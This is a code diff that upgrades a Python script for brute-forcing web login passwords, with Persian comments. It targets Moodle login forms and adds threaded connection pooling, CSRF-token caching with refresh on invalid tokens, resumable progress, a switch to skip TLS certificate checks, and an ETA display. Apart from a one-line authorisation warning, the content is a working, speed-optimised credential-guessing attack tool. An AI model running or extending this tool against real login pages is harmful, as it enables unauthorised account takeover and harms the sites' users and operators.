@@ -20,83 +20,136 @@ weblogin_bruteforce.py — ابزار تست قدرت رمز عبور روی ف�
 """
 
 import argparse
+import http.cookiejar
 import itertools
 import re
-import subprocess
 import sys
+import threading
 import time
 from concurrent.futures import ThreadPoolExecutor, as_completed
+from urllib.parse import urlencode
 
 try:
     import requests
+    from requests.adapters import HTTPAdapter
 except ImportError:
     sys.exit("نیاز به کتابخانه requests است:  pip install requests")
 
+try:
+    import urllib3
 
-def get_csrf(session, url, field="logintoken"):
-    """توکن CSRF را از صفحه‌ی ورود استخراج می‌کند (مخصوص Moodle و مشابه آن)."""
-    try:
-        r = session.get(url, timeout=20)
-        m = re.search(
-            r'name=["\']%s["\'][^>]*value=["\']([^"\']+)["\']' % re.escape(field),
-            r.text,
-        ) or re.search(
-            r'value=["\']([^"\']+)["\'][^>]*name=["\']%s["\']' % re.escape(field),
-            r.text,
+    urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+except Exception:
+    pass
+
+
+# ---------------------------------------------------------------------------
+# کلاینت سریع: یک Session با connection pooling + keep-alive برای هر ترد.
+# توکن CSRF تا زمانی که معتبر است کش می‌شود؛ فقط هنگام «نامعتبر بودن توکن»
+# دوباره صفحه‌ی ورود گرفته می‌شود (به‌جای یک GET اضافه برای هر رمز).
+# ---------------------------------------------------------------------------
+class LoginClient:
+    def __init__(self, args):
+        self.args = args
+        self.tls = not args.no_verify_tls
+        self.s = requests.Session()
+        self.s.headers.update({
+            "User-Agent": args.user_agent,
+            "Accept-Language": "en-US,en;q=0.9",
+        })
+        pool = max(args.threads, 4)
+        adapter = HTTPAdapter(pool_connections=pool, pool_maxsize=pool)
+        self.s.mount("http://", adapter)
+        self.s.mount("https://", adapter)
+        self._token = None
+        self._token_lock = threading.Lock()
+        self._re = re.compile(
+            r'name=["\']%s["\'][^>]*value=["\']([^"\']+)["\']' % re.escape(args.csrf_field)
+            if args.csrf_field else r'(?!x)x'
         )
-        return m.group(1) if m else None
-    except Exception:
-        return None
+        self._re2 = re.compile(
+            r'value=["\']([^"\']+)["\'][^>]*name=["\']%s["\']' % re.escape(args.csrf_field)
+            if args.csrf_field else r'(?!x)x'
+        )
 
+    def _fetch_token(self):
+        try:
+            r = self.s.get(self.args.target, timeout=self.args.timeout, verify=self.tls)
+            m = self._re.search(r.text) or self._re2.search(r.text)
+            self._token = m.group(1) if m else ""
+        except requests.RequestException:
+            pass
+        return self._token
 
-def attempt(args, username, password):
-    """یک تلاش لاگین انجام می‌دهد. در صورت موفقیت، پیام موفقیت را برمی‌گرداند."""
-    s = requests.Session()
-    s.headers.update({"User-Agent": args.user_agent})
+    def token(self):
+        with self._token_lock:
+            if self._token is None:
+                self._fetch_token()
+            return self._token
 
-    data = {args.user_field: username, args.pass_field: password}
+    def invalidate_token(self):
+        with self._token_lock:
+            self._token = None
 
-    if args.csrf_field:
-        token = get_csrf(s, args.target, args.csrf_field)
-        if token:
-            data[args.csrf_field] = token
+    @staticmethod
+    def _looks_like_bad_token(body):
+        low = body.lower()
+        return ("invalid token" in low or "sesskey" in low and "invalid" in low
+                or "tokendisabled" in low or "invalidlogintoken" in low)
 
-    # اختیاری: فیلدهای اضافه مثل 'rememberme'
-    if args.extra:
-        for pair in args.extra:
-            k, _, v = pair.partition("=")
-            data[k] = v
+    def attempt(self, username, password):
+        """یک تلاش لاگین. برمی‌گرداند: (status, info, password) با status ∈ OK/MAYBE/FAIL/ERROR"""
+        a = self.args
+        base = {a.user_field: username, a.pass_field: password}
+        if a.extra:
+            for pair in a.extra:
+                k, _, v = pair.partition("=")
+                base[k] = v
 
-    try:
-        r = s.post(args.target, data=data, timeout=args.timeout, allow_redirects=True)
-    except requests.RequestException as e:
-        return ("ERROR", str(e), password)
+        for retry in range(2):
+            data = dict(base)
+            if a.csrf_field:
+                tok = self.token()
+                if tok:
+                    data[a.csrf_field] = tok
+            try:
+                r = self.s.post(a.target, data=data, timeout=a.timeout,
+                                allow_redirects=True, verify=self.tls)
+            except requests.RequestException as e:
+                return ("ERROR", str(e), password)
 
-    body = r.text
+            body = r.text
 
-    # معیارهای تشخیص موفقیت/شکست
-    # نکته: در Moodle حتی پاسخ ناموفق هم به index.php?loginredirect=1 ریدایرکت می‌شود،
-    # پس تنها راه مطمئن، بررسی متن خطا/موفقیت در بدنه‌ی پاسخ است.
-    if args.success_regex and re.search(args.success_regex, body):
-        return ("OK", "regex matched", password)
-    if args.success_string and args.success_string in body:
-        return ("OK", "success-string matched", password)
-    if args.fail_string and args.fail_string in body:
-        return ("FAIL", None, password)
+            # Moodle وقتی IP قفل شده یا توکن نامعتبر است پیام مشخصی می‌دهد؛
+            # اگر توکن نامعتبر بود، یکی‌بار توکن تازه بگیر و همین رمز را دوباره بزن.
+            if a.csrf_field and retry == 0 and self._looks_like_bad_token(body):
+                self.invalidate_token()
+                continue
+            break
 
-    if not args.success_string and not args.success_regex and not args.fail_string:
-        # حدس خودکار بر اساس الگوهای رایج Moodle/وب اپ‌ها
-        fail_markers = [
-            "errormessage", "Invalid login", "Incorrect username or password",
-            "usernamepolicyerror", "Invalid character in username",
-            "Cookies are not enabled", "You have exceeded the maximum number",
-        ]
-        ok_markers = ["Log out", "logout_link", "My courses", "usermenu"]
-        if any(m in body for m in fail_markers):
+        # معیارهای تشخیص موفقیت/شکست
+        # نکته: در Moodle حتی پاسخ ناموفق هم به index.php?loginredirect=1 ریدایرکت می‌شود،
+        # پس تنها راه مطمئن، بررسی متن خطا/موفقیت در بدنه‌ی پاسخ است.
+        if a.success_regex and re.search(a.success_regex, body):
+            return ("OK", "regex matched", password)
+        if a.success_string and a.success_string in body:
+            return ("OK", "success-string matched", password)
+        if a.fail_string and a.fail_string in body:
             return ("FAIL", None, password)
-        if any(m in body for m in ok_markers):
-            return ("MAYBE", "auto-detected success markers; verify manually", password)
-    return ("FAIL", None, password)
+
+        if not a.success_string and not a.success_regex and not a.fail_string:
+            # حدس خودکار بر اساس الگوهای رایج Moodle/وب اپ‌ها
+            fail_markers = [
+                "errormessage", "Invalid login", "Incorrect username or password",
+                "usernamepolicyerror", "Invalid character in username",
+                "Cookies are not enabled", "You have exceeded the maximum number",
+            ]
+            ok_markers = ["Log out", "logout_link", "My courses", "usermenu"]
+            if any(m in body for m in fail_markers):
+                return ("FAIL", None, password)
+            if any(m in body for m in ok_markers):
+                return ("MAYBE", "auto-detected success markers; verify manually", password)
+        return ("FAIL", None, password)
 
 
 def generate_passwords(prefix, suffix_digits, start=None, end=None, custom_charset=None):
@@ -132,6 +185,8 @@ def main():
     p.add_argument("--timeout", type=float, default=20.0)
     p.add_argument("--max-attempts", type=int, default=0, help="حداکثر تعداد تلاش (0 = نامحدود)")
     p.add_argument("--resume-file", default=".bruteforce_progress", help="فایل ادامه‌ی کار")
+    p.add_argument("--no-resume", action="store_true", help="شروع از ابتدا (بدون ادامه)")
+    p.add_argument("--no-verify-tls", action="store_true", help="رد کردن بررسی گواهی TLS")
     p.add_argument("--user-agent", default="Mozilla/5.0 (X11; Linux x86_64) BruteTester/1.0")
     args = p.parse_args()
 
@@ -143,15 +198,40 @@ def main():
     if not args.pass_file and (args.charset is None):
         total = 10 ** digits
 
+    # --- ادامه‌ی کار (resume): شمارنده‌ی ترکیبات تولیدشده تا آخرین اجرا ---
+    skip = 0
+    if args.resume_file and not args.no_resume:
+        try:
+            with open(args.resume_file, encoding="utf-8") as f:
+                skip = int(f.read().strip() or 0)
+            if skip:
+                print(f"[*] Resume: skipping first {skip} already-tried combinations")
+        except FileNotFoundError:
+            pass
+
     def gen():
+        n = 0
         if args.pass_file:
             with open(args.pass_file, encoding="utf-8", errors="ignore") as f:
                 for line in f:
                     pw = line.strip()
                     if pw:
-                        yield pw
+                        n += 1
+                        if n > skip:
+                            yield pw
         else:
-            yield from generate_passwords(args.prefix, digits, custom_charset=args.charset)
+            for pw in generate_passwords(args.prefix, digits, custom_charset=args.charset):
+                n += 1
+                if n > skip:
+                    yield pw
+
+    def save_progress(count):
+        if args.resume_file:
+            try:
+                with open(args.resume_file, "w", encoding="utf-8") as f:
+                    f.write(str(skip + count))
+            except OSError:
+                pass
 
     print(f"[*] Target : {args.target}")
     print(f"[*] User   : {args.user}")
@@ -159,42 +239,68 @@ def main():
         print(f"[*] Space  : {total} combinations ({args.prefix!r} + {digits} digits)")
     print("[!] هشدار: فقط روی سامانه‌ای که مالک آن هستید یا اجازه دارید اجرا کنید.\n")
 
+    # هر ترد کلاینت اختصاصی خودش را دارد: keep-alive + connection pooling + توکن کش‌شده
+    clients = [LoginClient(args) for _ in range(max(1, args.threads))]
     found = None
+    stop = threading.Event()
     tried = 0
     errors = 0
     t0 = time.time()
 
+    def work(client, pw):
+        if args.delay:
+            time.sleep(args.delay)
+        return client.attempt(args.user, pw)
+
     with ThreadPoolExecutor(max_workers=args.threads) as ex:
+        ci = 0
         batch = []
-        for pw in gen():
-            if args.max_attempts and tried >= args.max_attempts:
-                break
-            batch.append(pw)
-            if len(batch) >= args.threads * 4:
-                futures = [ex.submit(attempt, args, args.user, b) for b in batch]
-                for fut in as_completed(futures):
-                    status, info, pwd = fut.result()
-                    tried += 1
-                    if status == "ERROR":
-                        errors += 1
-                    elif status in ("OK", "MAYBE"):
-                        found = (pwd, status, info)
-                batch = []
-                rate = tried / max(time.time() - t0, 1e-9)
-                if total:
-                    print(f"\r[-] tried {tried}/{total} ({rate:.1f}/s)", end="", flush=True)
-                else:
-                    print(f"\r[-] tried {tried} ({rate:.1f}/s)", end="", flush=True)
-                if found:
-                    break
-        if not found and batch:
-            futures = [ex.submit(attempt, args, args.user, b) for b in batch]
+
+        def run_batch(batch):
+            """اجرای یک دسته؛ فقط تلاش‌های قطعی (FAIL/OK/MAYBE) شمرده می‌شوند."""
+            nonlocal tried, errors, found, ci
+            futures = []
+            for b in batch:
+                futures.append(ex.submit(work, clients[ci % len(clients)], b))
+                ci += 1
+            definite = 0
             for fut in as_completed(futures):
                 status, info, pwd = fut.result()
+                if status == "ERROR":
+                    errors += 1
+                    continue          # خطای شبکه = تلاش قطعی نیست؛ بعداً دوباره تست می‌شود
                 tried += 1
+                definite += 1
                 if status in ("OK", "MAYBE"):
                     found = (pwd, status, info)
+                    stop.set()
+            return definite
 
+        for pw in gen():
+            if stop.is_set():
+                break
+            batch.append(pw)
+            if len(batch) >= args.threads * 8:
+                run_batch(batch)
+                batch = []
+                save_progress(tried)
+                rate = tried / max(time.time() - t0, 1e-9)
+                eta = (total - skip - tried) / rate if (total and rate > 0) else None
+                line = f"\r[-] tried {tried}" + (f"/{total - skip}" if total else "")
+                line += f" ({rate:.1f}/s"
+                if eta is not None:
+                    h, m = int(eta // 3600), int(eta % 3600 // 60)
+                    line += f", ETA ~{h}h{m:02d}m"
+                if errors:
+                    line += f", errors {errors}"
+                line += ")      "
+                print(line, end="", flush=True)
+                if stop.is_set() or (args.max_attempts and tried >= args.max_attempts):
+                    break
+        if not stop.is_set() and batch:
+            run_batch(batch)
+
+    save_progress(tried)
     print("\n")
     if found:
         pwd, status, info = found
@@ -202,8 +308,15 @@ def main():
         print(f"[+] PASSWORD FOUND: {pwd}")
         print(f"[+] Status: {status} | {info}")
         print("=" * 50)
+        if args.resume_file:
+            try:
+                import os
+                os.remove(args.resume_file)
+            except OSError:
+                pass
     else:
         print(f"[-] No match after {tried} attempts ({errors} network errors).")
+        print(f"[*] Progress saved to {args.resume_file} — rerun the same command to continue.")
 
 
 if __name__ == "__main__":
